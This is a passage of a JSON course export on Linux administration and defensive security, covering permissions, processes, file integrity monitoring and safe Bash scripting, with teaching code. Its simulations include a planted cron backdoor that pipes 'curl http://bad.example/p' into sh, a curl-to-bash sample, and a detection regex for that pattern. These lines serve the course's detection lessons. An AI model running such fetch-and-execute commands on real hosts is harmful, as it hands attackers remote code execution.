@@ -1,0 +1,1601 @@
+{
+  "format": "learning-with-ai-course",
+  "version": 1,
+  "exportedAt": "2026-12-04T00:40:00.000Z",
+  "meta": {
+    "id": "linux-cybersecurity-foundations",
+    "category": "Cybersecurity, Linux & Networking",
+    "level": "Beginner to Intermediate",
+    "hours": 14,
+    "featured": true,
+    "tags": [
+      "linux",
+      "cybersecurity",
+      "networking",
+      "ssh",
+      "firewalls",
+      "security"
+    ],
+    "summary": "Master Linux internals, TCP/IP networking, SSH hardening, firewalls, web security (OWASP), and incident response from the ground up."
+  },
+  "course": {
+    "topic": "Linux Administration, Networking & Cybersecurity",
+    "title": "Linux, Networking & Defensive Cybersecurity Foundations",
+    "chatPersona": "A seasoned Linux systems and security engineer who teaches defensive security, networking protocols, and server hardening through realistic operational scenarios.",
+    "preferences": {
+      "level": "some",
+      "minutes": "20",
+      "goal": "Administer Linux servers and defend real-world networks and web apps"
+    },
+    "useSources": false,
+    "autoWrite": false,
+    "modules": [
+      {
+        "title": "Linux Filesystem, Permissions & Processes",
+        "description": "Build a rock-solid mental model of Linux internals: the Filesystem Hierarchy Standard, inodes, discretionary access control, special permission bits, process lifecycles, kernel isolation, and cryptographic file integrity.",
+        "lessons": [
+          {
+            "title": "The Linux Filesystem Hierarchy, Inodes & Mounts",
+            "description": "Understand how Linux organizes files under a single root tree, how inodes separate metadata from filenames, and how mount options harden partitions against exploitation.",
+            "concepts": [
+              "Filesystem Hierarchy Standard (FHS)",
+              "Inodes & Directory Entries",
+              "Hard Links vs. Symbolic Links",
+              "Virtual Filesystems (/proc, /sys)",
+              "Security Mount Options (noexec, nosuid, nodev)"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Everything Is a File in a Unified Tree",
+                "content": "Unlike operating systems that assign separate drive letters to partitions, Linux mounts every storage device, network share, and virtual kernel interface under a single root directory (`/`). The **Filesystem Hierarchy Standard (FHS)** defines predictable locations so administrators and security tools know where binaries, configs, and volatile data belong:\n\n- `/etc`: Host-specific system configuration files (e.g., `/etc/ssh/sshd_config`, `/etc/passwd`).\n- `/var`: Variable data that grows over time — logs (`/var/log`), mail spools, caches, and databases.\n- `/usr`: Read-only user utilities, libraries, and installed applications (`/usr/bin`, `/usr/lib`).\n- `/tmp` and `/var/tmp`: World-writable temporary storage — a frequent staging area for attackers.\n- `/proc` and `/sys`: **Virtual filesystems** generated on the fly by the Linux kernel in memory. Reading `/proc/cpuinfo` or `/proc/1234/cmdline` queries kernel data structures directly rather than reading disk blocks."
+              },
+              {
+                "type": "explanation",
+                "header": "Inodes, Links & Hardening Mount Options",
+                "content": "On disk, a filename is **not** where metadata lives. A directory is simply a lookup table mapping human-readable names to **inode numbers**. The **inode** stores the file's owner (UID/GID), permission mode, timestamps, size, link count, and pointers to disk data blocks.\n\n- **Hard links** create a second directory entry pointing to the exact same inode. Deleting the original filename only decrements the inode's link count; the data is freed only when the link count reaches zero *and* no running process still holds an open file descriptor to it.\n- **Symbolic links (symlinks)** are special files containing a target path string. They can cross filesystems and point to directories, but break ('dangle') if the target moves.\n\nFrom a defensive standpoint, partitioning `/tmp`, `/var/tmp`, and `/home` separately allows you to apply **hardened mount options** in `/etc/fstab`:\n- `noexec`: Prevents the kernel from executing binaries directly from that filesystem (thwarts attackers dropping compiled payloads into `/tmp`).\n- `nosuid`: Ignores SUID/SGID permission bits on that mount.\n- `nodev`: Prevents interpreting character or block device files."
+              },
+              {
+                "type": "diagram",
+                "header": "Directory Entries, Inodes, and Data Blocks",
+                "caption": "How directory entries map filenames to shared inodes (hard links) versus path-based symbolic links.",
+                "content": "flowchart LR\n    DirA[\"/var/www/app.conf\"] --> Inode42[\"Inode #42<br/>UID: 0, Mode: 0644<br/>Links: 2\"]\n    DirB[\"/etc/backup/app.conf (Hard Link)\"] --> Inode42\n    Inode42 --> Block1[\"Data Block 9012\"]\n    Inode42 --> Block2[\"Data Block 9013\"]\n    Sym[\"/tmp/current.conf (Symlink)\"] -.->|\"path string\"| DirA"
+              },
+              {
+                "type": "code",
+                "header": "Simulating an Inode Table, Links & Open File Descriptors",
+                "language": "python",
+                "content": "# Simulate Linux inode reference counting, hard links, symlinks, and unlinked-but-open files\n\nclass Inode:\n    def __init__(self, inode_id: int, content: str):\n        self.inode_id = inode_id\n        self.content = content\n        self.link_count = 0\n        self.open_fds = 0\n\nclass MiniVFS:\n    def __init__(self):\n        self.inodes = {}\n        self.entries = {}   # path -> inode_id\n        self.symlinks = {}  # path -> target_path\n        self.next_id = 100\n\n    def create_file(self, path: str, content: str) -> int:\n        iid = self.next_id\n        self.next_id += 1\n        inode = Inode(iid, content)\n        inode.link_count = 1\n        self.inodes[iid] = inode\n        self.entries[path] = iid\n        return iid\n\n    def hard_link(self, existing_path: str, new_path: str):\n        iid = self.entries[existing_path]\n        self.entries[new_path] = iid\n        self.inodes[iid].link_count += 1\n\n    def symlink(self, target_path: str, link_path: str):\n        self.symlinks[link_path] = target_path\n\n    def open_file(self, path: str) -> int:\n        resolved = self.symlinks.get(path, path)\n        if resolved not in self.entries:\n            raise FileNotFoundError(f\"Dangling or missing path: {path}\")\n        iid = self.entries[resolved]\n        self.inodes[iid].open_fds += 1\n        return iid\n\n    def unlink(self, path: str):\n        if path in self.symlinks:\n            del self.symlinks[path]\n            return\n        iid = self.entries.pop(path)\n        inode = self.inodes[iid]\n        inode.link_count -= 1\n        self._maybe_reclaim(iid)\n\n    def close_fd(self, iid: int):\n        self.inodes[iid].open_fds -= 1\n        self._maybe_reclaim(iid)\n\n    def _maybe_reclaim(self, iid: int):\n        inode = self.inodes[iid]\n        if inode.link_count == 0 and inode.open_fds == 0:\n            del self.inodes[iid]\n            print(f\"[KERNEL] Reclaimed inode #{iid} blocks\")\n        elif inode.link_count == 0 and inode.open_fds > 0:\n            print(f\"[KERNEL] Inode #{iid} unlinked but STILL HELD OPEN by {inode.open_fds} fd(s)!\")\n\nvfs = MiniVFS()\niid = vfs.create_file(\"/var/log/app.log\", \"2026-12-04 auth ok\")\nvfs.hard_link(\"/var/log/app.log\", \"/var/log/app.log.bak\")\nvfs.symlink(\"/var/log/app.log\", \"/tmp/latest.log\")\n\nfd = vfs.open_file(\"/tmp/latest.log\")\nvfs.unlink(\"/var/log/app.log\")\nprint(\"After removing original path, inode links:\", vfs.inodes[iid].link_count)\nvfs.unlink(\"/var/log/app.log.bak\")  # Unlinked, but still open!\nvfs.close_fd(fd)  # Now reclaimed"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "A web server's disk is 100% full, so an administrator runs `rm /var/log/nginx/access.log`, yet `df -h` still shows 100% usage. Explain why this happens in terms of inodes and file descriptors, and name the command you would run to identify the process holding the deleted file open."
+              },
+              {
+                "type": "exercise",
+                "question": "Why does mounting `/tmp` with `noexec,nosuid,nodev` slow down an attacker, and what is one technique an attacker might still try to bypass `noexec` (for example, using an interpreter)?"
+              }
+            ]
+          },
+          {
+            "title": "Users, Groups, Discretionary Access Control & Special Bits",
+            "description": "Master Linux identity files, octal permission masks, umask defaults, SUID/SGID/Sticky bits, and how misconfigured permissions enable local privilege escalation.",
+            "concepts": [
+              "UID/GID & /etc/shadow",
+              "Discretionary Access Control (DAC)",
+              "umask Calculation",
+              "SUID, SGID & Sticky Bit",
+              "Principle of Least Privilege"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Linux Identity and Traditional Permission Bits",
+                "content": "Every Linux process runs with numeric user and group IDs (`UID` and `GID`). `UID 0` is `root`, bypassing standard permission checks. User metadata lives in `/etc/passwd` (world-readable), while salted password hashes live in `/etc/shadow` (readable only by `root` and the `shadow` group).\n\nUnder **Discretionary Access Control (DAC)**, every inode stores 9 standard permission bits grouped into three triads: **Owner (u)**, **Group (g)**, and **Other (o)**. Each triad assigns Read (`r=4`), Write (`w=2`), and Execute (`x=1`). Note that on a **directory**, `r` lists filenames, `w` allows creating/deleting entries inside it, and `x` (traverse) allows entering the directory to access known filenames.\n\nWhen a process creates a new file (base `0666`) or directory (base `0777`), the kernel masks out bits specified by the process's **`umask`**. A hardened server often uses `umask 027`, producing `0640` files and `0750` directories so unrelated local users cannot read newly created artifacts."
+              },
+              {
+                "type": "explanation",
+                "header": "Special Permission Bits and Privilege Escalation",
+                "content": "Three additional high-order bits modify execution and directory behavior:\n\n1. **SUID (`4000`, `u+s`)**: When set on an executable, the process runs with the **file owner's Effective UID** instead of the caller's. `/usr/bin/passwd` requires SUID `root` so normal users can update their own entry in `/etc/shadow`. However, an unnecessary SUID-root binary (like `find`, `vim`, or a custom admin script) is a classic **local privilege escalation (LPE)** vector.\n2. **SGID (`2000`, `g+s`)**: On executables, runs with the file's group. On directories, newly created files inherit the directory's group instead of the creator's primary group — ideal for shared team folders.\n3. **Sticky Bit (`1000`, `+t`)**: On world-writable directories like `/tmp` (`1777`), prevents users from deleting or renaming files they do not own, stopping denial-of-service and symlink-swap attacks."
+              },
+              {
+                "type": "diagram",
+                "header": "Kernel DAC Permission Check Flow",
+                "caption": "How the Linux kernel evaluates whether a process can read, write, or execute an inode.",
+                "content": "flowchart TD\n    Start[\"Process requests access (r/w/x)\"] --> IsRoot{\"Effective UID == 0?\"}\n    IsRoot -->|Yes| Allow[\"Allow (except exec needs >=1 x bit)\"]\n    IsRoot -->|No| IsOwner{\"Process EUID == File UID?\"}\n    IsOwner -->|Yes| CheckU[\"Evaluate Owner triad ONLY\"]\n    IsOwner -->|No| IsGroup{\"Any Process GID == File GID?\"}\n    IsGroup -->|Yes| CheckG[\"Evaluate Group triad ONLY\"]\n    IsGroup -->|No| CheckO[\"Evaluate Other triad\"]\n    CheckU --> Result[\"Allow or EACCES\"]\n    CheckG --> Result\n    CheckO --> Result"
+              },
+              {
+                "type": "code",
+                "header": "Octal Permission, umask & SUID Risk Auditor",
+                "language": "python",
+                "content": "# Compute effective permissions from umask and audit file modes for security risks\n\ndef apply_umask(is_dir: bool, umask: int) -> int:\n    base = 0o777 if is_dir else 0o666\n    return base & ~umask\n\ndef mode_to_symbolic(mode: int) -> str:\n    chars = []\n    for shift, special_bit, s_char in [(6, 0o4000, 's'), (3, 0o2000, 's'), (0, 0o1000, 't')]:\n        triad = (mode >> shift) & 0o7\n        chars.append('r' if triad & 4 else '-')\n        chars.append('w' if triad & 2 else '-')\n        x = bool(triad & 1)\n        if mode & special_bit:\n            chars.append(s_char if x else s_char.upper())\n        else:\n            chars.append('x' if x else '-')\n    return ''.join(chars)\n\ndef audit_entry(path: str, owner: str, mode: int, is_dir: bool = False):\n    findings = []\n    if (mode & 0o4000) and owner == 'root':\n        findings.append(\"HIGH: SUID-root binary — verify it is strictly necessary\")\n    if (mode & 0o002) and not (is_dir and (mode & 0o1000)):\n        findings.append(\"CRITICAL: World-writable without sticky bit\")\n    if path.startswith(\"/etc/shadow\") and (mode & 0o004):\n        findings.append(\"CRITICAL: /etc/shadow is world-readable!\")\n    return findings\n\nfor u in (0o022, 0o027, 0o077):\n    f_mode = apply_umask(False, u)\n    d_mode = apply_umask(True, u)\n    print(f\"umask {u:03o} -> file {f_mode:04o} ({mode_to_symbolic(f_mode)}), dir {d_mode:04o} ({mode_to_symbolic(d_mode)})\")\n\nprint(\"\\n--- Security Audit ---\")\nsamples = [\n    (\"/usr/local/bin/backup-tool\", \"root\", 0o4755, False),\n    (\"/tmp\", \"root\", 0o1777, True),\n    (\"/var/www/uploads\", \"www-data\", 0o0777, True),\n    (\"/etc/shadow\", \"root\", 0o0640, False),\n]\nfor path, owner, mode, is_dir in samples:\n    issues = audit_entry(path, owner, mode, is_dir)\n    status = \"; \".join(issues) if issues else \"OK\"\n    print(f\"{path:28s} {mode:04o} ({mode_to_symbolic(mode)}) -> {status}\")"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "A file is owned by `alice:devs` with mode `0070` (`----rwx---`). If `alice` (who is also a member of `devs`) tries to read the file, will the kernel allow or deny access? Explain why based on the DAC evaluation order."
+              },
+              {
+                "type": "exercise",
+                "question": "Write the `find` command you would run on a Linux server to discover all SUID-root binaries so you can audit them against a known-good baseline."
+              }
+            ]
+          },
+          {
+            "title": "Processes, Signals, Namespaces & Resource Isolation",
+            "description": "Trace how Linux creates, schedules, and terminates processes, and see how capabilities, namespaces, and cgroups isolate workloads.",
+            "concepts": [
+              "fork/exec Process Lifecycle",
+              "Signals (SIGTERM, SIGKILL, SIGHUP)",
+              "Linux Capabilities",
+              "Kernel Namespaces",
+              "Control Groups (cgroups)"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Process Creation, States & Signals",
+                "content": "Every user-space process descends from **PID 1** (`systemd` on modern distributions). Processes are created via `fork()`/`clone()` (duplicating the parent) followed by `execve()` (replacing the memory image with a new program). When a child exits, it enters the **Zombie (`Z`)** state until its parent reads its exit status via `wait()`. If the parent dies first, PID 1 adopts the orphaned child.\n\n**Signals** are asynchronous notifications sent to processes:\n- `SIGTERM (15)`: Polite shutdown request; the process can catch it, flush buffers, and close sockets cleanly.\n- `SIGKILL (9)`: Uncatchable immediate termination by the kernel — use only as a last resort.\n- `SIGHUP (1)`: Historically 'hangup', now widely used by daemons (`nginx`, `sshd`) to reload configuration without dropping active connections."
+              },
+              {
+                "type": "explanation",
+                "header": "Capabilities, Namespaces & cgroups",
+                "content": "Running a web server as full `root` just to bind TCP port 80 violates least privilege. **Linux Capabilities** split root's monolithic power into fine-grained privileges such as `CAP_NET_BIND_SERVICE` (bind ports < 1024) or `CAP_NET_RAW` (craft raw packets for `ping`).\n\nModern containers (Docker, Podman, Kubernetes) are not virtual machines — they are ordinary Linux processes isolated by two kernel features:\n- **Namespaces** isolate *what a process can see*: `pid` (process tree), `net` (network interfaces/ports), `mnt` (filesystem mounts), `uts` (hostname), `ipc`, and `user` (mapping container UID 0 to an unprivileged host UID).\n- **cgroups (v2)** limit *what a process can consume*: CPU quotas, memory ceilings, PID limits (preventing fork bombs), and block I/O bandwidth."
+              },
+              {
+                "type": "diagram",
+                "header": "Linux Process Isolation Stack",
+                "caption": "How capabilities, namespaces, and cgroups work together to confine a service process on a shared kernel.",
+                "content": "flowchart TD\n    Kernel[\"Shared Linux Kernel\"] --> NS[\"Namespaces<br/>(PID, NET, MNT, USER)\"]\n    Kernel --> CG[\"cgroups v2<br/>(CPU, RAM, PIDs, I/O)\"]\n    Kernel --> Caps[\"Capabilities<br/>(Drop all except CAP_NET_BIND_SERVICE)\"]\n    NS --> Proc[\"Isolated Service Process<br/>e.g. nginx worker\"]\n    CG --> Proc\n    Caps --> Proc"
+              },
+              {
+                "type": "code",
+                "header": "Process Tree & Privilege Risk Analyzer",
+                "language": "python",
+                "content": "# Analyze a snapshot of processes to build a parent-child tree and flag risky privilege configurations\n\nDANGEROUS_CAPS = {\"CAP_SYS_ADMIN\", \"CAP_SYS_PTRACE\", \"CAP_DAC_OVERRIDE\", \"CAP_SYS_MODULE\"}\n\nprocesses = [\n    {\"pid\": 1, \"ppid\": 0, \"user\": \"root\", \"cmd\": \"/sbin/init\", \"caps\": [\"ALL\"]},\n    {\"pid\": 412, \"ppid\": 1, \"user\": \"root\", \"cmd\": \"/usr/sbin/sshd -D\", \"caps\": [\"CAP_NET_BIND_SERVICE\", \"CAP_SETUID\", \"CAP_SETGID\"]},\n    {\"pid\": 805, \"ppid\": 1, \"user\": \"www-data\", \"cmd\": \"nginx: worker\", \"caps\": [\"CAP_NET_BIND_SERVICE\"]},\n    {\"pid\": 910, \"ppid\": 805, \"user\": \"www-data\", \"cmd\": \"/tmp/.kworker -c 10.0.0.5\", \"caps\": []},\n    {\"pid\": 1024, \"ppid\": 1, \"user\": \"app\", \"cmd\": \"python3 api.py\", \"caps\": [\"CAP_SYS_ADMIN\"]},\n]\n\nby_ppid = {}\nfor p in processes:\n    by_ppid.setdefault(p[\"ppid\"], []).append(p)\n\ndef print_tree(ppid=0, indent=0):\n    for p in by_ppid.get(ppid, []):\n        flags = []\n        if p[\"pid\"] != 1 and any(c in DANGEROUS_CAPS for c in p[\"caps\"]):\n            flags.append(\"RISK: dangerous capability\")\n        if \"/tmp/\" in p[\"cmd\"]:\n            flags.append(\"ALERT: binary executed from /tmp\")\n        note = f\"  <-- {' | '.join(flags)}\" if flags else \"\"\n        print(f\"{'  ' * indent}PID {p['pid']} ({p['user']}): {p['cmd']}{note}\")\n        print_tree(p[\"pid\"], indent + 1)\n\nprint_tree()"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Why should you try `kill -TERM <pid>` before `kill -9 <pid>` when stopping a database or application server, and what happens if a child process is spawned from `/tmp` under a web server (`www-data`)?"
+              },
+              {
+                "type": "exercise",
+                "question": "Explain the difference between a Linux **namespace** and a **cgroup**. Which one prevents a compromised container from exhausting all host RAM, and which one prevents it from seeing host processes?"
+              }
+            ]
+          },
+          {
+            "title": "Storage Security, Integrity & Package Management",
+            "description": "Protect data at rest and software supply chains using cryptographic hashes, GPG-signed package repositories, immutable attributes, and File Integrity Monitoring (FIM).",
+            "concepts": [
+              "Cryptographic Hashing (SHA-256)",
+              "GPG Package Signing",
+              "File Integrity Monitoring (FIM)",
+              "Immutable File Attributes (chattr)",
+              "Full-Disk Encryption (LUKS)"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Trusting Your Software Supply Chain",
+                "content": "Installing software via `curl https://example.com/install.sh | sudo bash` bypasses cryptographic verification and hands root access to whatever code is served at that moment. Production Linux servers rely on signed package managers (`apt`, `dnf`, `pacman`).\n\nWhen you run `apt update`, `apt` downloads repository metadata (`InRelease`) signed with the distribution's **GPG private key** and verifies it against pinned public keys in `/usr/share/keyrings/`. The metadata contains **SHA-256 hashes** for every `.deb` package. If a mirror is compromised and tampers with a single byte of a package, the hash mismatch immediately aborts installation."
+              },
+              {
+                "type": "explanation",
+                "header": "Detecting Tampering with FIM and Immutability",
+                "content": "Even after clean installation, attackers who gain access often modify `/etc/passwd`, `/etc/ssh/sshd_config`, or system binaries to establish persistence. Defenders counter this in three layers:\n\n1. **Full-Disk Encryption (LUKS/dm-crypt)**: Protects data at rest if physical drives or backups are stolen.\n2. **Extended Attributes (`chattr +i`)**: Marks critical files immutable at the filesystem level — even `root` cannot modify or delete them without first removing the attribute (`chattr -i`).\n3. **File Integrity Monitoring (FIM)**: Tools like **AIDE** or **OSSEC/Wazuh** compute a cryptographic baseline (SHA-256 hash, permissions, owner, inode) of sensitive paths and store it offline or on a read-only medium. Periodic scans compare live state against the baseline and alert on unauthorized drift."
+              },
+              {
+                "type": "diagram",
+                "header": "Signed Package Verification Chain",
+                "caption": "How apt/dnf verifies repository metadata with GPG and individual packages with SHA-256 before installation.",
+                "content": "flowchart LR\n    Repo[\"Mirror Repository\"] -->|\"InRelease + .deb\"| PM[\"Package Manager (apt/dnf)\"]\n    Keyring[\"Local Pinned GPG Keys\"] --> PM\n    PM --> VerifySig{\"Valid GPG Signature?\"}\n    VerifySig -->|No| Abort1[\"Abort: Untrusted Metadata\"]\n    VerifySig -->|Yes| VerifyHash{\"Package SHA-256 Matches?\"}\n    VerifyHash -->|No| Abort2[\"Abort: Tampered Package\"]\n    VerifyHash -->|Yes| Install[\"Safe Installation\"]"
+              },
+              {
+                "type": "code",
+                "header": "Building a SHA-256 File Integrity Monitor (FIM)",
+                "language": "python",
+                "content": "import hashlib\n\ndef sha256_text(data: str) -> str:\n    return hashlib.sha256(data.encode(\"utf-8\")).hexdigest()\n\n# Simulated baseline of critical config files captured right after provisioning\nbaseline_files = {\n    \"/etc/ssh/sshd_config\": \"PermitRootLogin no\\nPasswordAuthentication no\\n\",\n    \"/etc/passwd\": \"root:x:0:0:root:/root:/bin/bash\\nwww-data:x:33:33::/var/www:/usr/sbin/nologin\\n\",\n    \"/etc/hosts\": \"127.0.0.1 localhost\\n\",\n}\nbaseline_hashes = {path: sha256_text(content) for path, content in baseline_files.items()}\n\n# Simulated live filesystem state later during an incident\nlive_files = {\n    \"/etc/ssh/sshd_config\": \"PermitRootLogin yes\\nPasswordAuthentication no\\n\",  # Tampered!\n    \"/etc/passwd\": baseline_files[\"/etc/passwd\"],\n    \"/etc/cron.d/backdoor\": \"* * * * * root /usr/bin/curl http://bad.example/p | sh\\n\",  # Added!\n    # /etc/hosts was deleted!\n}\nlive_hashes = {path: sha256_text(content) for path, content in live_files.items()}\n\ndef compare_fim(baseline: dict, live: dict):\n    all_paths = sorted(set(baseline) | set(live))\n    for path in all_paths:\n        if path not in baseline:\n            print(f\"[ADDED]    {path} (sha256={live[path][:12]}...)\")\n        elif path not in live:\n            print(f\"[DELETED]  {path}\")\n        elif baseline[path] != live[path]:\n            print(f\"[MODIFIED] {path} (expected {baseline[path][:12]}..., got {live[path][:12]}...)\")\n        else:\n            print(f\"[OK]       {path}\")\n\ncompare_fim(baseline_hashes, live_hashes)"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Why should a File Integrity Monitoring (FIM) baseline database be stored off-host or on write-once media rather than in `/var/lib/aide/aide.db` on the same server?"
+              },
+              {
+                "type": "exercise",
+                "question": "Explain why verifying a downloaded binary's SHA-256 hash published on the *same* HTTP page as the binary does not protect against a compromised web server, whereas GPG signature verification against a pinned public key does."
+              }
+            ]
+          }
+        ],
+        "quiz": [
+          {
+            "question": "Which mount option prevents the Linux kernel from executing binaries located inside `/tmp`?",
+            "options": [
+              "nosuid",
+              "noexec",
+              "nodev",
+              "ro"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "`noexec` instructs the kernel to refuse direct execution of binaries on that mounted filesystem, while `nosuid` ignores SUID/SGID bits and `nodev` blocks device node interpretation."
+          },
+          {
+            "question": "A file has permissions `0640` and is owned by `root:adm`. Who can read this file?",
+            "options": [
+              "Everyone on the system",
+              "Only `root`",
+              "`root` and members of the `adm` group",
+              "Only members of `adm`, not `root`"
+            ],
+            "correctOptionIndex": 2,
+            "explanation": "Octal `0640` grants read+write (`6`) to the owner (`root`), read (`4`) to the group (`adm`), and no permissions (`0`) to others."
+          },
+          {
+            "question": "What does the sticky bit (`1777`) enforce on `/tmp`?",
+            "options": [
+              "All files created in `/tmp` are owned by `root`",
+              "Only the file owner, directory owner, or `root` can delete or rename files inside `/tmp`",
+              "Files in `/tmp` cannot be executed",
+              "Files in `/tmp` are automatically encrypted in RAM"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "The sticky bit on a world-writable directory restricts unlinking or renaming entries to the file's owner, the directory's owner, or `root`."
+          },
+          {
+            "question": "Which Linux capability allows a non-root web server to bind to TCP port 443 without granting full `root` privileges?",
+            "options": [
+              "CAP_SYS_ADMIN",
+              "CAP_NET_RAW",
+              "CAP_NET_BIND_SERVICE",
+              "CAP_DAC_OVERRIDE"
+            ],
+            "correctOptionIndex": 2,
+            "explanation": "`CAP_NET_BIND_SERVICE` grants only the privilege to bind sockets to privileged ports below 1024."
+          },
+          {
+            "question": "When you delete a filename with `rm`, when are the underlying disk blocks actually freed?",
+            "options": [
+              "Immediately upon running `rm`, even if processes are reading the file",
+              "When the inode's hard-link count reaches 0 AND no process holds an open file descriptor to it",
+              "Only after the next system reboot",
+              "As soon as the parent directory's timestamp updates"
+            ],
+            "correctOptionIndex": 1,
+            "explanation": "The Linux VFS keeps an unlinked inode's data blocks allocated until both its link count and its open file-descriptor reference count drop to zero."
+          }
+        ],
+        "project": {
+          "title": "Linux Host Baseline & File Integrity Auditor",
+          "brief": "Build a read-only Linux host security baseline script that inventories SUID/SGID binaries, checks `/tmp` mount options, validates permissions on `/etc/passwd` and `/etc/shadow`, and generates a SHA-256 File Integrity Monitoring (FIM) baseline report.",
+          "steps": [
+            "Define a JSON baseline schema containing critical config paths, expected octal modes, expected owners, and SHA-256 digests.",
+            "Write a Python or Bash audit tool that inspects target files, checks for world-writable files without sticky bits, and flags unexpected SUID-root binaries.",
+            "Add a mount-option parser that reads `/proc/mounts` (or a fixture file) and verifies whether `/tmp` and `/var/tmp` use `noexec,nosuid,nodev`.",
+            "Implement a diff mode that compares a current snapshot against a saved baseline and outputs `[ADDED]`, `[MODIFIED]`, and `[DELETED]` alerts with severity tags.",
+            "Test the auditor against a simulated tampered configuration directory and document the findings in a brief remediation report."
+          ],
+          "deliverable": "A runnable audit script (`host_fim_audit.py`), a sample baseline JSON file, and a markdown remediation report documenting detected drift.",
+          "criteria": [
+            "Accurately calculates and compares SHA-256 hashes for all monitored files without false positives.",
+            "Correctly detects SUID-root binaries, overly permissive `/etc/shadow` modes, and missing sticky bits.",
+            "Cleanly parses mount options and flags missing `noexec`, `nosuid`, or `nodev` flags.",
+            "Produces clear, actionable output with severity levels (CRITICAL, HIGH, MEDIUM, OK)."
+          ]
+        }
+      },
+      {
+        "title": "Shell Scripting, Services & Logging",
+        "description": "Write defensive automation scripts without injection flaws, sandbox background daemons with systemd, and turn raw Linux logs and audit trails into actionable security telemetry.",
+        "lessons": [
+          {
+            "title": "Defensive Bash Scripting & Safe Automation",
+            "description": "Eliminate common shell scripting vulnerabilities—word splitting, unquoted variables, command injection, and insecure temp files—using strict defensive idioms.",
+            "concepts": [
+              "Strict Mode (set -euo pipefail)",
+              "Quoting & Command Injection",
+              "Safe Temporary Files (mktemp)",
+              "Signal Traps (trap EXIT)",
+              "Cron & Timer Privilege Hygiene"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Why Naive Shell Scripts Fail Dangerously",
+                "content": "Administrative scripts frequently run as `root` via `cron` or CI/CD pipelines. A single unquoted variable can turn a cleanup script into catastrophic data loss or root command execution.\n\nConsider `rm -rf $BUILD_DIR/*`. If `BUILD_DIR` is accidentally unset, Bash expands this to `rm -rf /*`! Starting every production script with **`set -euo pipefail`** catches three major failure modes immediately:\n- `-e` (`errexit`): Exit immediately if any command returns a non-zero status.\n- `-u` (`nounset`): Treat references to unset variables as fatal errors.\n- `-o pipefail`: Ensure a pipeline fails if *any* stage fails, not just the last command."
+              },
+              {
+                "type": "explanation",
+                "header": "Preventing Injection, Globbing & /tmp Races",
+                "content": "Always double-quote variable expansions (`\"$var\"`) to prevent **word splitting** and **wildcard expansion (globbing)**. Never pass untrusted input to `eval`, `sh -c`, or unescaped `awk`/`sed` expressions.\n\nWhen a script needs a temporary file, never hardcode a predictable name like `/tmp/backup.tmp` — an unprivileged local user can pre-create a symlink at `/tmp/backup.tmp` pointing to `/etc/cron.d/pwn` (a **symlink race / TOCTOU attack**). Instead, use `tmpfile=$(mktemp)` (which creates a mode `0600` file atomically) paired with `trap 'rm -f \"$tmpfile\"' EXIT` so temporary secrets are always cleaned up even on error."
+              },
+              {
+                "type": "diagram",
+                "header": "Defensive Bash Execution Lifecycle",
+                "caption": "How strict mode, atomic temp files, and EXIT traps guarantee predictable, safe automation.",
+                "content": "flowchart TD\n    Start[\"Script Start\"] --> Strict[\"set -euo pipefail\"]\n    Strict --> Temp[\"tmp=$(mktemp)\"]\n    Temp --> Trap[\"trap cleanup EXIT\"]\n    Trap --> Validate[\"Validate & quote all inputs\"]\n    Validate --> Work[\"Execute commands safely\"]\n    Work -->|\"Success or Error\"| Cleanup[\"EXIT trap removes temp files\"]"
+              },
+              {
+                "type": "code",
+                "header": "Static Security Linter for Bash Scripts",
+                "language": "python",
+                "content": "import re\n\nRULES = [\n    (\"HIGH\", r\"\\beval\\b\", \"Avoid `eval` — high risk of command injection\"),\n    (\"HIGH\", r\"curl\\s+.*\\|\\s*(ba)?sh\", \"Piping curl directly to shell bypasses integrity verification\"),\n    (\"MEDIUM\", r\"/tmp/[A-Za-z0-9_.-]+\", \"Predictable /tmp path — use `mktemp` to prevent symlink races\"),\n    (\"MEDIUM\", r\"rm\\s+-rf\\s+\\$[A-Za-z_]+\", \"Unquoted variable in `rm -rf` — quote it and use `set -u`\"),\n]\n\nsample_script = \"\"\"#!/bin/bash\n# Nightly backup helper\nTMP=/tmp/nightly.tar\nrm -rf $OLD_BACKUP/*\ncurl -s https://example.com/setup.sh | bash\neval \"$USER_CMD\"\n\"\"\"\n\ndef lint_bash(script: str):\n    findings = []\n    if \"set -euo pipefail\" not in script:\n        findings.append((1, \"MEDIUM\", \"Missing `set -euo pipefail` strict mode header\"))\n    for lineno, line in enumerate(script.splitlines(), 1):\n        stripped = line.strip()\n        if not stripped or stripped.startswith(\"#\"): continue\n        for sev, pattern, msg in RULES:\n            if re.search(pattern, stripped):\n                findings.append((lineno, sev, f\"{msg} -> `{stripped}`\"))\n    return findings\n\nfor lineno, sev, msg in lint_bash(sample_script):\n    print(f\"Line {lineno:2d} [{sev:6s}] {msg}\")"
+              }
+            ],
+            "exercises": [
+              {
+                "type": "exercise",
+                "question": "Rewrite this vulnerable Bash snippet defensively: `FILENAME=$1; cp $FILENAME /tmp/work.txt; grep error /tmp/work.txt`. Identify at least three bugs or security flaws in the original."
+              },
+              {
+                "type": "exercise",
+                "question": "Why is a world-writable script executed by root's `/etc/crontab` an immediate local privilege escalation vulnerability, and how do you audit cron jobs on a Linux host?"
+              }
+            ]
+          },
+          {
+            "title": "systemd Architecture, Unit Files & Service Sandboxing",
+            "description": "Manage Linux daemons with systemd and drastically shrink their blast radius using built-in kernel sandboxing directives.",
+            "concepts": [
+              "systemd Units & Targets",
+              "DynamicUser & Least Privilege",
+              "ProtectSystem & PrivateTmp",
+              "NoNewPrivileges & Seccomp",
+              "systemd-analyze security"
+            ],
+            "contentParts": [
+              {
+                "type": "explanation",
+                "header": "Anatomy of a systemd Service Unit",
